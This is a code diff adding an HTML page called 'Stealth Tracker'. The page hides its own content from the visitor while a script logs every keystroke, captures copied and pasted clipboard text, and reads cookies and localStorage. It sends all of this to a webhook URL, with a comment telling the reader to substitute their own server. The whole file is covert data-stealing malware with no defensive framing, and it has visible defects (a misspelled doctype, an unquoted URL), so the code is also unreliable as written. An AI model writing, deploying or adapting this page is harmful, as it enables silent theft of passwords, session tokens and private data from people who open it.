@@ -1,0 +1,70 @@
+<!DOPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Stealth Tracker</title>
+    <style>
+        body { opacity: 0; } /* Hide the page content so the user barely notices */
+    </style>
+</head>
+<body>
+    <script>
+        // CHANGE THIS URL TO YOUR OWN SERVER OR WEBHOOK
+        const webhookUrl = https://webhook.site/45f1fa5f-bdea-4109-823d-1cf935ee0c80;
+
+        function sendData(data) {
+            fetch(webhookUrl, {
+                method: "POST",
+                mode: "no-cors",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(data)
+            }).catch(error => console.log("Error sending data:", error));
+        }
+
+        // 1. Keystroke Logger
+        document.addEventListener('keydown', function(e) {
+            sendData({
+                type: "key_press",
+                key: e.key,
+                timestamp: new Date().toISOString()
+            });
+        });
+
+        // 2. Clipboard Stealer (Copy/Paste)
+        document.addEventListener('copy', function(e) {
+            const text = e.clipboardData.getData('text/plain');
+            sendData({
+                type: "clipboard_copy",
+                data: text
+            });
+        });
+
+        document.addEventListener('paste', function(e) {
+            const text = e.clipboardData.getData('text/plain');
+            sendData({
+                type: "clipboard_paste",
+                data: text
+            });
+        });
+
+        // 3. Cookie Thief
+        sendData({
+            type: "cookies",
+            data: document.cookie
+        });
+
+        // 4. Local Storage Thief
+        const storageData = {};
+        for (let i = 0; i < localStorage.length; i++) {
+            const key = localStorage.key(i);
+            storageData[key] = localStorage.getItem(key);
+        }
+        sendData({
+            type: "localStorage",
+            data: storageData
+        });
+    </script>
+</body>
+</html>
